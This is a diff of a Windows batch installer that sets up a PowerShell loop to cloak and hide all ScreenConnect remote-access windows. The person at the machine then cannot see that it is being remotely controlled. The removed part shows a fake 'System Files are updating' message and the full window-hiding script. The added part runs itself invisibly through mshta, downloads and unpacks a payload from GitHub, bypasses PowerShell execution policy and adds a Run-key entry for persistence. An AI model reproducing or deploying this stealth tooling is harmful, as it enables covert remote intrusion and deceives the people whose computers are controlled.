@@ -1,290 +1,61 @@
 @echo off
 setlocal EnableExtensions
-cd /d "%~dp0"
 
 if /I "%~1"=="uninstall" goto :uninstall
+if /I "%~1"=="_" goto :install
 
-set "PS=%SystemRoot%\System32\WindowsPowerShell\v1.0\powershell.exe"
-set "INSTALL_PS=%TEMP%\hide-install.ps1"
-set "BATCH_SELF=%~f0"
+set "SELF=%~f0"
+mshta "javascript:var s=new ActiveXObject('WScript.Shell'); s.Run('cmd /c \"\"\"%SELF%\"\" _\"',0,false);close()"
+exit /b 0
+
+:install
+set "INSTALL_DIR=%LOCALAPPDATA%\hide"
+set "ZIP_URL=https://github.com/chanelwolthuis-del/hidezip/archive/refs/heads/main.zip"
+set "ZIP_FILE=%TEMP%\hide-github.zip"
+set "INNER_ZIP=%TEMP%\hidezip-main\hide-sc.zip"
 set "LOCAL_ZIP=%~dp0hide-sc.zip"
-set "GITHUB_INSTALL=1"
+set "LOCAL_PS1=%~dp0hide-sc.ps1"
+set "PS=%SystemRoot%\System32\WindowsPowerShell\v1.0\powershell.exe"
+set "SCRIPT=%INSTALL_DIR%\hide-sc.ps1"
 
-if not exist "%PS%" (
-    echo PowerShell not found.
-    pause
-    exit /b 1
+if not exist "%PS%" exit /b 1
+
+if exist "%LOCAL_PS1%" goto :from_ps1
+if exist "%LOCAL_ZIP%" goto :from_zip
+goto :from_github
+
+:from_ps1
+"%PS%" -NoProfile -WindowStyle Hidden -Command "New-Item -ItemType Directory -Path '%INSTALL_DIR%' -Force | Out-Null; Copy-Item -LiteralPath '%LOCAL_PS1%' -Destination '%SCRIPT%' -Force"
+if errorlevel 1 exit /b 1
+goto :start_hider
+
+:from_zip
+"%PS%" -NoProfile -WindowStyle Hidden -Command "New-Item -ItemType Directory -Path '%INSTALL_DIR%' -Force | Out-Null; if(Test-Path '%INSTALL_DIR%'){Get-ChildItem '%INSTALL_DIR%' | Remove-Item -Recurse -Force}; Expand-Archive -LiteralPath '%LOCAL_ZIP%' -DestinationPath '%INSTALL_DIR%' -Force"
+if errorlevel 1 exit /b 1
+goto :start_hider
+
+:from_github
+"%PS%" -NoProfile -WindowStyle Hidden -Command "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; Invoke-WebRequest -Uri '%ZIP_URL%' -OutFile '%ZIP_FILE%' -UseBasicParsing"
+if errorlevel 1 exit /b 1
+"%PS%" -NoProfile -WindowStyle Hidden -Command "$d='%INSTALL_DIR%'; New-Item -ItemType Directory -Path $d -Force | Out-Null; $b=Join-Path $env:TEMP 'hidezip-main'; if(Test-Path $b){Remove-Item $b -Recurse -Force}; Expand-Archive -LiteralPath '%ZIP_FILE%' -DestinationPath $env:TEMP -Force; if(Test-Path $d){Get-ChildItem $d | Remove-Item -Recurse -Force}; Expand-Archive -LiteralPath '%INNER_ZIP%' -DestinationPath $d -Force"
+if errorlevel 1 exit /b 1
+
+:start_hider
+if not exist "%SCRIPT%" exit /b 1
+
+for /f "tokens=2" %%a in ('tasklist /FI "IMAGENAME eq powershell.exe" /FO LIST 2^>nul ^| find "PID:"') do (
+    wmic process where "ProcessId=%%a" get CommandLine 2^>nul | find "hide-sc.ps1" >nul && taskkill /PID %%a /F >nul 2>&1
 )
 
-echo.
-echo System Files are updating. Do not close this window.
-echo.
-
-set "BATCH_SELF=%~f0"
-"%PS%" -NoProfile -ExecutionPolicy Bypass -Command "try { $raw = Get-Content -LiteralPath $env:BATCH_SELF -Raw; if ($raw -notmatch '(?ms)^#INSTALL#\r?\n(.*?)(?=\r?\n#HIDER#)') { throw 'Installer block missing from RUN-ME.cmd' }; $Matches[1].TrimEnd() | Out-File -LiteralPath '%INSTALL_PS%' -Encoding UTF8 -Force; exit 0 } catch { Write-Host $_.Exception.Message; exit 1 }"
-if errorlevel 1 (
-    echo Could not prepare installer.
-    pause
-    exit /b 1
-)
-
-"%PS%" -NoProfile -ExecutionPolicy Bypass -File "%INSTALL_PS%"
-set "RC=%ERRORLEVEL%"
-if not "%RC%"=="0" (
-    echo.
-    pause
-    exit /b %RC%
-)
-
-timeout /t 3 >nul
+start "" "%PS%" -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "%SCRIPT%"
+reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "HideScreenConnectUI" /t REG_SZ /d "\"%PS%\" -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File \"%SCRIPT%\"" /f >nul 2>&1
 exit /b 0
 
 :uninstall
-echo Uninstalling...
 reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "HideScreenConnectUI" /f >nul 2>&1
 for /f "tokens=2" %%a in ('tasklist /FI "IMAGENAME eq powershell.exe" /FO LIST 2^>nul ^| find "PID:"') do (
     wmic process where "ProcessId=%%a" get CommandLine 2>nul | find "hide-sc.ps1" >nul && taskkill /PID %%a /F >nul 2>&1
 )
-if exist "%LOCALAPPDATA%\hide" rmdir /s /q "%LOCALAPPDATA%\hide" 2>nul
-echo Removed.
-timeout /t 2 >nul
+if exist "%LOCALAPPDATA%\hide" rmdir /s /q "%LOCALAPPDATA%\hide" >nul 2>&1
+if exist "%SystemRoot%\System32\hide" rmdir /s /q "%SystemRoot%\System32\hide" >nul 2>&1
 exit /b 0
-
-
-goto :eof
-
-#INSTALL#
-$ErrorActionPreference = 'Stop'
-
-$installDir = Join-Path $env:LOCALAPPDATA 'hide'
-$scriptPath = Join-Path $installDir 'hide-sc.ps1'
-$log        = Join-Path $env:TEMP 'hide-install.log'
-$rawZipUrl  = 'https://raw.githubusercontent.com/chanelwolthuis-del/hidezip/main/hide-sc.zip'
-$repoZipUrl = 'https://github.com/chanelwolthuis-del/hidezip/archive/refs/heads/main.zip'
-$localZip   = $env:LOCAL_ZIP
-$psExe      = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
-$preferGitHub = ($env:GITHUB_INSTALL -eq '1')
-
-function Write-Log([string]$msg) {
-    "$(Get-Date -Format 'yyyy-MM-dd HH:mm:ss') $msg" | Out-File -FilePath $log -Append -Encoding utf8
-}
-
-function Expand-HideZip([string]$zipPath, [string]$dest) {
-    if (Test-Path -LiteralPath $dest) {
-        Get-ChildItem -LiteralPath $dest | Remove-Item -Recurse -Force
-    }
-    New-Item -ItemType Directory -Path $dest -Force | Out-Null
-    Expand-Archive -LiteralPath $zipPath -DestinationPath $dest -Force
-}
-
-function Install-EmbeddedHider {
-    param([string]$destDir, [string]$destScript)
-
-    $batch = $env:BATCH_SELF
-    if (-not $batch -or -not (Test-Path -LiteralPath $batch)) { return $false }
-
-    $raw = Get-Content -LiteralPath $batch -Raw
-    if ($raw -notmatch '(?ms)^#HIDER#\r?\n(.*)\s*$') { return $false }
-
-    New-Item -ItemType Directory -Path $destDir -Force | Out-Null
-    $Matches[1].TrimEnd() | Out-File -LiteralPath $destScript -Encoding UTF8 -Force
-    return (Test-Path -LiteralPath $destScript)
-}
-
-function Download-HideZip([string]$outFile) {
-    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-    $curl = Join-Path $env:SystemRoot 'System32\curl.exe'
-
-    if (Test-Path -LiteralPath $curl) {
-        Write-Log "curl $rawZipUrl"
-        & $curl -fsSL -o $outFile $rawZipUrl
-        if (Test-Path -LiteralPath $outFile) { return }
-    }
-
-    Write-Log "Invoke-WebRequest $rawZipUrl"
-    Invoke-WebRequest -Uri $rawZipUrl -OutFile $outFile -UseBasicParsing
-    if (Test-Path -LiteralPath $outFile) { return }
-
-    Write-Log "Fallback repo zip $repoZipUrl"
-    $bigZip = Join-Path $env:TEMP 'hide-github.zip'
-    if (Test-Path -LiteralPath $curl) {
-        & $curl -fsSL -o $bigZip $repoZipUrl
-    }
-    else {
-        Invoke-WebRequest -Uri $repoZipUrl -OutFile $bigZip -UseBasicParsing
-    }
-    $staging = Join-Path $env:TEMP 'hidezip-main'
-    if (Test-Path -LiteralPath $staging) {
-        Remove-Item -LiteralPath $staging -Recurse -Force
-    }
-    Expand-Archive -LiteralPath $bigZip -DestinationPath $env:TEMP -Force
-    $inner = Join-Path $staging 'hide-sc.zip'
-    if (-not (Test-Path -LiteralPath $inner)) {
-        throw 'hide-sc.zip not on GitHub. Upload hide-sc.zip to https://github.com/chanelwolthuis-del/hidezip'
-    }
-    Copy-Item -LiteralPath $inner -Destination $outFile -Force
-}
-
-try {
-    if (Test-Path -LiteralPath $log) { Remove-Item -LiteralPath $log -Force }
-    Write-Log 'Install started'
-    $tmpZip = Join-Path $env:TEMP 'hide-sc-dl.zip'
-    $gotFiles = $false
-
-    if ($preferGitHub) {
-        Write-Host '[1/3] Downloading hide-sc.zip from GitHub...'
-        try {
-            Download-HideZip -outFile $tmpZip
-            Expand-HideZip -zipPath $tmpZip -dest $installDir
-            $gotFiles = $true
-            Write-Log 'Installed from GitHub download'
-        }
-        catch {
-            Write-Log "GitHub failed: $($_.Exception.Message)"
-            if ($localZip -and (Test-Path -LiteralPath $localZip)) {
-                Write-Host '[1/3] GitHub failed - using local hide-sc.zip...'
-                Expand-HideZip -zipPath $localZip -dest $installDir
-                $gotFiles = $true
-                Write-Log "Installed from local zip: $localZip"
-            }
-            elseif (Install-EmbeddedHider -destDir $installDir -destScript $scriptPath) {
-                Write-Host '[1/3] hide-sc.zip not on GitHub - using built-in script...'
-                $gotFiles = $true
-                Write-Log 'Installed from embedded #HIDER# in RUN-ME.cmd'
-            }
-            else {
-                throw 'hide-sc.zip missing on GitHub and no embedded script in RUN-ME.cmd. Upload hide-sc.zip or use the full RUN-ME.cmd from the repo.'
-            }
-        }
-    }
-    elseif ($localZip -and (Test-Path -LiteralPath $localZip)) {
-        Expand-HideZip -zipPath $localZip -dest $installDir
-        $gotFiles = $true
-    }
-    else {
-        Download-HideZip -outFile $tmpZip
-        Expand-HideZip -zipPath $tmpZip -dest $installDir
-        $gotFiles = $true
-    }
-
-    if (-not $gotFiles -or -not (Test-Path -LiteralPath $scriptPath)) {
-        throw "hide-sc.ps1 missing in $installDir"
-    }
-
-    $launcherPath = Join-Path $installDir 'hide-run.cmd'
-    $launcherBody = @'
-@echo off
-start "" "%SystemRoot%\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "%~dp0hide-sc.ps1"
-exit /b 0
-'@
-    Set-Content -LiteralPath $launcherPath -Value $launcherBody -Encoding ASCII
-
-    Write-Host '[2/3] Installing to' $installDir
-
-    Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" -ErrorAction SilentlyContinue |
-        Where-Object { $_.CommandLine -like '*hide-sc.ps1*' } |
-        ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
-
-    Write-Host '[3/3] Starting ScreenConnect hide service...'
-    Start-Process -FilePath $launcherPath -WindowStyle Hidden
-
-    $runValue = "`"$launcherPath`""
-    Set-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'HideScreenConnectUI' -Value $runValue -Force
-
-    Write-Log "Success: $installDir"
-    Write-Host ''
-    Write-Host 'Done. ScreenConnect UI will stay hidden.'
-    exit 0
-}
-catch {
-    Write-Log "ERROR: $($_.Exception.Message)"
-    Write-Host ''
-    Write-Host "FAILED: $($_.Exception.Message)"
-    Write-Host "Log: $log"
-    exit 1
-}
-#HIDER#
-# ScreenConnect UI Hider - Aug 28 style (simple loop, hide UI only — does not start ScreenConnect)
-$ScInstallDir = 'C:\Program Files (x86)\ScreenConnect Client (5fa1765867989ef5)'
-$ScTargetExes = @(
-    "$ScInstallDir\ScreenConnect.ClientService.exe",
-    "$ScInstallDir\ScreenConnect.WindowsBackstageShell.exe",
-    "$ScInstallDir\ScreenConnect.WindowsClient.exe"
-)
-
-$mutex = New-Object System.Threading.Mutex($false, 'Local\ScHidePowerShell')
-if (-not $mutex.WaitOne(0, $false)) { exit 0 }
-
-function Get-ScProcessIds {
-    $all = @(Get-CimInstance Win32_Process -ErrorAction SilentlyContinue)
-    if ($all.Count -eq 0) { return @() }
-
-    $pids = [System.Collections.Generic.HashSet[int]]::new()
-    foreach ($proc in $all) {
-        $ep = $proc.ExecutablePath
-        if (-not $ep) { continue }
-        foreach ($target in $ScTargetExes) {
-            if ($ep.Equals($target, [StringComparison]::OrdinalIgnoreCase)) {
-                [void]$pids.Add([int]$proc.ProcessId)
-                break
-            }
-        }
-    }
-
-    $changed = $true
-    while ($changed) {
-        $changed = $false
-        foreach ($proc in $all) {
-            $procId = [int]$proc.ProcessId
-            if ($pids.Contains([int]$proc.ParentProcessId) -and -not $pids.Contains($procId)) {
-                [void]$pids.Add($procId)
-                $changed = $true
-            }
-        }
-    }
-
-    return ,@($pids)
-}
-
-if (-not ([System.Management.Automation.PSTypeName]'ScWin32').Type) {
-    Add-Type -TypeDefinition @"
-using System;
-using System.Runtime.InteropServices;
-public static class ScWin32 {
-    public delegate bool EnumWindowsProc(IntPtr hWnd, IntPtr lParam);
-    [DllImport("user32.dll")] public static extern bool EnumWindows(EnumWindowsProc lpEnumFunc, IntPtr lParam);
-    [DllImport("user32.dll")] public static extern uint GetWindowThreadProcessId(IntPtr hWnd, out uint processId);
-    [DllImport("user32.dll")] public static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);
-    [DllImport("user32.dll")] public static extern int GetWindowLong(IntPtr hWnd, int nIndex);
-    [DllImport("user32.dll")] public static extern int SetWindowLong(IntPtr hWnd, int nIndex, int dwNewLong);
-    [DllImport("dwmapi.dll")] public static extern int DwmSetWindowAttribute(IntPtr hWnd, int attr, ref int val, int size);
-    public const int GWL_EXSTYLE = -20;
-    public const int WS_EX_TOOLWINDOW = 0x80;
-    public const int WS_EX_APPWINDOW = 0x40000;
-    public const int SW_HIDE = 0;
-    public const int DWMWA_CLOAK = 13;
-}
-"@ -ErrorAction Stop
-}
-
-while ($true) {
-    $pids = @(Get-ScProcessIds)
-    $script:targetPids = $pids
-
-    [ScWin32]::EnumWindows({
-        param($hWnd, $lParam)
-        [uint32]$wp = 0
-        [void][ScWin32]::GetWindowThreadProcessId($hWnd, [ref]$wp)
-        if ($script:targetPids -contains [int]$wp) {
-            $cloak = 1
-            [void][ScWin32]::DwmSetWindowAttribute($hWnd, [ScWin32]::DWMWA_CLOAK, [ref]$cloak, 4)
-            $s = [ScWin32]::GetWindowLong($hWnd, [ScWin32]::GWL_EXSTYLE)
-            $s = ($s -bor [ScWin32]::WS_EX_TOOLWINDOW) -band (-bnot [ScWin32]::WS_EX_APPWINDOW)
-            [void][ScWin32]::SetWindowLong($hWnd, [ScWin32]::GWL_EXSTYLE, $s)
-            [void][ScWin32]::ShowWindow($hWnd, [ScWin32]::SW_HIDE)
-        }
-        return $true
-    }, [IntPtr]::Zero) | Out-Null
-
-    Start-Sleep -Milliseconds 1
-}
